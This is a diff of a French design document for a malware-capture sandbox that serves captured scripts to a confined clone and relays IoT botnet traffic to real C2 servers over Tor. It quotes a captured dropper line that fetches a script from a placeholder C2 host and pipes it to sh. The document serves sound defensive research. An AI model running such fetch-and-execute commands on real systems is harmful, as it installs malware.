@@ -46,6 +46,13 @@ Suite de #4661 (C2 Catcher adaptateurs). Trois volets. **Tous OFF par défaut**,
   CPU/mémoire/disque (cgroup du LXC), **un seul pensionnaire à la fois** (quota à élargir plus tard). `permanence-retirer ID`.
 - Arrêt automatique si une borne est franchie ; audité. Disque : passages déjà sur SSD (gk6).
 
+> **État de livraison (0.20.0, #4663).** Livrés et testés : V1b (catalogue + aiguillage HTTP acceptant), V-vivant
+> (relais C2 par Tor + capture modules), V4 (réponse DHT privée bornée), Signalement (alertes.jsonl + demande garde +
+> audit, débit borné), et les gestes d'armement `c2.json` (vivant/v4). **Reste à faire** (livré documenté, orchestration
+> cgroup/LXC non testable en CI unitaire) : cette section Permanence (cgroup dédié, un seul pensionnaire,
+> `propositions.jsonl` + Hall, gestes `permanence-armer|retirer`) ; et la glu orchestrateur — dépôt catalogue du geste
+> `c2-iothunt-servir`, relais `<run>/alertes-garde/` → secubox-garde / audit / Hall dans `passage.py`.
+
 ## V4 — DHT privée (Mozi)
 
 - Étend le décodeur `c2_dht.go` (observation, #4661) d'une **réponse** bornée aux `find_node`/`get_peers` : ne désigne
@@ -63,11 +70,21 @@ Constat (11/12, rejeu des sessions iothunt `20261210T091150Z…`, `20261208T2328
 `wget http://<C2>:8081/agent/install?token=… ; sh`. Le port 8081 tombe sur l'acceptant TCP (ne sert rien) et #4657
 refuse la requête (`?token=`). L'agent ne s'installe donc jamais dans le clone → V1 (checkin/poll → OK 60) jamais exercé.
 
-Pour garder iothunt vivant dans le vivarium, le C2 Catcher doit SERVIR lui-même, inertement, les artefacts iothunt
-au clone :
-- Reconnaître `/agent/install` et `/agent/agent.sh` (quel que soit le port, via l'acceptant + un aiguillage HTTP) et
-  répondre avec le script CAPTURÉ correspondant, pris dans le CATALOGUE du banc (jamais un nouveau binaire) — armé par
-  geste, jamais par défaut (c'est servir du code au clone). Le `token`/`agent_id` restent ceux du script capturé.
-- L'agent s'installe alors et commence ses `checkin`/`poll` → V1 répond `OK 60`/vide → on observe le robot vivant.
-- Rien n'est exécuté côté hôte ; tout reste dans le clone confiné, sortie coupée au puits (sauf C2 armé par Tor).
-Invariant : ne JAMAIS servir un install/agent non issu d'une capture déjà au catalogue ; geste explicite ; OFF par défaut.
+Pour garder iothunt vivant dans le vivarium, DEUX chemins (précision du propriétaire, 11/12), tous deux implémentés :
+
+- **path 1 — servir du CATALOGUE (défaut, inerte).** `/agent/install` et `/agent/agent.sh` sont servis au clone depuis
+  le CATALOGUE du passage (artefacts DÉJÀ capturés, jamais un binaire neuf). C'est la remise de catalogue déjà en place
+  (#4574/#4657, verdict `catalogue`), qui sert MÊME avec une query string (`?token=…`) : seul le nom final compte.
+  L'agent s'installe → ses `checkin`/`poll` tombent sur l'adaptateur iothunt → `OK 60`/vide → robot observé. Aucune
+  sortie réelle. Catalogue vide ⇒ 404 (#4661/#4574 inchangé). Le geste `c2-iothunt-servir ID` ne fait que DÉPOSER les
+  artefacts capturés dans `passages/<id>/catalogue/` ; rien à armer côté puits. (Côté aiguillage : l'acceptant TCP route
+  déjà un flux HTTP `GET` — dont `/agent/*` sur un port haut comme 8081 — vers le gestionnaire via `trier`+`remettreHTTP`.)
+
+- **path 2 — RELAIS par Tor (armé, mode vivant).** Quand la destination d'origine figure dans la liste blanche vivant
+  (`c2-vivant-armer`), la requête `/agent/install?token=…` est RELAYÉE vers le vrai C2 PAR TOR seulement (`composerTor`),
+  query string CONSERVÉE (protocole du C2) ; on récupère l'install réel et ses évolutions, captés dans `c2/modules/<sha>`,
+  jamais exécutés ni déposés dans le clone. Tor absent/refus ⇒ connexion coupée, JAMAIS en clair, JAMAIS notre IP.
+
+Le refus des query strings du relais NOMMÉ de session (#4657, anti-exfiltration EN CLAIR) reste intact : path 2 est un
+chemin distinct, Tor-only, borné, limité aux seuls C2 explicitement armés. Invariant : sans armement, aucune sortie
+réelle ; ne JAMAIS servir un artefact hors catalogue ; le relais réel est Tor-only et borné.
